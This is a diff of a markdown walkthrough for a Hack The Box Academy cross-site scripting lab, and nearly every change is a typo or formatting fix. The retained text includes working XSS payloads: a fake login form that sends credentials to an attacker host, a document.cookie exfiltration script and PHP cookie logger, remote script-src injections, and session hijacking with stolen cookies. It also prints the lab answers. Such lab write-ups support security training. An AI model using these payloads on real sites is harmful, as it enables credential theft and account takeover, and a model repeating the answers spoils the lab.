@@ -58,7 +58,7 @@ In this module, we dissect Reflected, Stored, and DOM-based XSS vectors. We craf
 
 #### Technical Methodology & Exploit Execution:
 
-first, lets open the website in the browser:
+first, let's open the website in the browser:
 `http://<target-IP>:<target-port>`
 
 
@@ -70,10 +70,10 @@ To get the cookie, we will add the following 'task':
 ```
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 ![Figure 1.2 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p001_02.jpg)
-*_Figure 1.2 — Lab execution and output verification (Page 1)_*
+*Figure 1.2 — Lab execution and output verification (Page 1)*
 
 
 ### Reflected XSS
@@ -92,13 +92,13 @@ and we will enter to the input box this payload:
 ```
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.3 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p002_03.jpg)
-*_Figure 2.3 — Lab execution and output verification (Page 2)_*
+*Figure 2.3 — Lab execution and output verification (Page 2)*
 
 
 ### DOM XSS
@@ -116,10 +116,10 @@ the 'task' we will add to the website input box is:
 ```
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p003_02.png)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 ### XSS Discovery
@@ -135,22 +135,25 @@ in this section we get to a new website:
 
 Which have 4 different input parameters, and we need to determine which one
 is XSS vulnerable.
-Lets use burpsuite to intercept registration request to see what are the
+Let's use burpsuite to intercept registration request to see what are the
 parameters names:
 
 The parameters names are 'fullname', 'username', 'password', 'email'.
 
-Now, lets use an automated tool called 'XSStrike' to determine which one of
-those parameter is vulnerable. Lets download and install it to our pwnbox:
+Now, let's use an automated tool called 'XSStrike' to determine which one of
+those parameter is vulnerable. Let's download and install it to our pwnbox:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
+```bash
 git clone https://github.com/s0md3v/XSStrike.git;
+```
+
 ```bash
 cd XSStrike;
 pip install -r requirements.txt;
@@ -168,10 +171,10 @@ email=jonsnow@winterfell.com"
 ```
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 
 > **Lab Question (Page 6)**: What type of XSS was found on the above server? "name only"
@@ -185,7 +188,7 @@ the screenshot on the tool execution above found a Reflected XSS (as
 we can see on the marked area of the screenshot)
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p006_01.png)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 
 ### Phishing
@@ -205,10 +208,10 @@ target server website at:
 We can use that to display URLs of images:
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 We can also use that to inject html code to manipulate the page structure –
@@ -216,28 +219,29 @@ such that a login page will appear:
 document.write('<h3>Please login to continue</h3><form
 action=http://[attacker-IP]:8081><input type="username"
 name="username" placeholder="Username"><input
-type="password" name="password"
-placeholder="Password"><input type="submit" name="submit"
-value="Login">&lt;/form>');
+
+```powershell
+type="password" name="password" placeholder="Password"><input type="submit" name="submit" value="Login">&lt;/form>');
+```
 we will notice that the the payload will add login, and prelude to send them to
 [attacker-IP]:8081 (I used [] instead of the usual <> in order not to confuse with
 the html angular brackets):
 
 
-Now, lets load the next page:
+Now, let's load the next page:
 `http://<target-IP>/phishing/send.php`
 
 
 It can take it any URL.
 
-Before we do anything to it – lets start netcat listner on ourpwnbox, listening to
+Before we do anything to it – let's start netcat listener on ourpwnbox, listening to
 port 8081
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 ```bash
@@ -245,7 +249,7 @@ nc -lnvp 8081
 ```
 
 
-Now, as the netcat running – we copy the index.php modifed URL (after the
+Now, as the netcat running – we copy the index.php modified URL (after the
 html injection:
 
 `http://<target-IP>/phishing/index.php?url=document.write%28%27%3Ch3%3EPleas`
@@ -261,31 +265,31 @@ the very trusting URL input box:
 On the send.php we may get 'Issue in sending URL!', but on the netcat listener:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 
 We get credentials! 'admin:p1zd0nt57341myp455'.
 
-Now lets go to
+Now let's go to
 `http://<target-IP>/phishing/login.php`
 
 
 And login with the obtained credentials
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 ### Session Hijacking
@@ -302,10 +306,10 @@ in this question – we go to '/hijacking' path:
 
 
 We get to a registration page with 5 parameters
-Lets try to make a registration:
+Let's try to make a registration:
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p011_01.png)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 
 Upon registration..
@@ -325,13 +329,13 @@ nc -lnvp 8081
 ```
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
 Now – we enter the following payload to every input field one by one:
@@ -353,24 +357,32 @@ Here is the request at how its seen in burpsuite:
 And the netcat incoming request:
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 Now that we have confirmed that the vulnerable input field is the image URL –
-lets exploit it:
+let's exploit it:
 First we have to create some files on the pwnbox:
 'index.js' and 'index.php'
-Lets start with index.js:
+Let's start with index.js:
+
+```bash
 touch index.js
+```
+
 in it we put the content:
 new Image().src='http://`<attacker-IP>`:8081/index.php?c='+document.cookie
 
 
 The next one is index.php:
+
+```bash
 touch index.php
+```
+
 in it we put the content:
 <?php
 if (isset($_GET['c'])) {
@@ -386,7 +398,7 @@ fclose($file);
 ?>
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -396,7 +408,7 @@ sudo php -S 0.0.0.0:8081
 ```
 
 
-Now that the php listener in on, lets inject to the image URL the following
+Now that the php listener in on, let's inject to the image URL the following
 payload:
 ```html
 <script src="http://[attacker-IP]:8081/index.js"></script>
@@ -410,10 +422,10 @@ javascript:eval('var a=document.createElement(\'script\');a.src=\'http://[attack
 attacker IP . *
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
 We have the cookie! 'cookie=c00k1355h0u1d8353cu23d'
@@ -421,23 +433,23 @@ We have the cookie! 'cookie=c00k1355h0u1d8353cu23d'
 
 But there will be some errors in communication. *
 
-Now that we have the cookie – lets go to
+Now that we have the cookie – let's go to
 `http://<target-IP>/hijacking/login.php`
 
 
-Lets insert the cookie in the firefox cookie editor:
+Let's insert the cookie in the firefox cookie editor:
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p016_04.jpg)
-*_Figure 16.4 — Lab execution and output verification (Page 16)_*
+*Figure 16.4 — Lab execution and output verification (Page 16)*
 
 
 Refresh the page:
@@ -450,13 +462,13 @@ steps:
 And restart the browser. **
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p017_02.png)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p017_03.png)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 ### Capstone: Skills Assessment
@@ -475,13 +487,13 @@ we get to this security blog page:
 
 Further down
 
-there is the Recent Post 'Welcome to Security Blog', lets enter it:
+there is the Recent Post 'Welcome to Security Blog', let's enter it:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p018_02.png)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 
 I will tell you directly that the vulnerable input field is the Website.
@@ -495,10 +507,10 @@ index.js:
 new Image().src='http://`<attacker-IP>`:8081/index.php?c='+document.cookie
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 
 index.php:
@@ -525,13 +537,13 @@ sudo php -S 0.0.0.0:8081
 ```
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 
-Now that everything in the receiver side is ready – lets 'leave a comment'.
+Now that everything in the receiver side is ready – let's 'leave a comment'.
 The Comment, Name and Email can be normal input values. For the Website
 however, our input will be the following:
 ```html
@@ -542,10 +554,10 @@ however, our input will be the following:
 And Post Comment..
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p021_02.jpg)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 
 When the comment was posted: we will get this at the php listener
@@ -553,7 +565,7 @@ When the comment was posted: we will get this at the php listener
 Flag included.
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/cross-site-scripting-xss/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 
 ---
